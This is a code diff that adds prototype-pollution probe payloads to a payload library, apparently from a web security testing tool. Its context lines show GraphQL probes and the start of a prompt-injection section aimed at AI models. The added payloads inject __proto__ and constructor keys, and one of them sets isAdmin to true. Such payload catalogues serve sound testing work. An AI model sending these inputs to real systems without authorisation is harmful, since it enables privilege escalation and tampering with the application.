@@ -53,6 +53,15 @@ _LIBRARY: dict[str, dict[str, tuple[str, list[str]]]] = {
             "{\"query\":\"{userr}\"}",
             "[{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"}]",
             "{\"query\":\"mutation{__typename}\"}"]),
+        "Prototype pollution": ("Pollute Object.prototype via __proto__/constructor — query-string and JSON-body "
+                                "forms (look for the injected key appearing on unrelated objects / behaviour change)", [
+            "__proto__[wyrmpp]=polluted",
+            "__proto__.wyrmpp=polluted",
+            "constructor[prototype][wyrmpp]=polluted",
+            "constructor.prototype.wyrmpp=polluted",
+            "{\"__proto__\":{\"wyrmpp\":\"polluted\"}}",
+            "{\"constructor\":{\"prototype\":{\"wyrmpp\":\"polluted\"}}}",
+            "{\"__proto__\":{\"isAdmin\":true}}"]),
     },
     "AI / LLM (OWASP LLM Top 10)": {
         "Prompt injection": ("Override the model's instructions (LLM01) — look for the marker in the reply", [
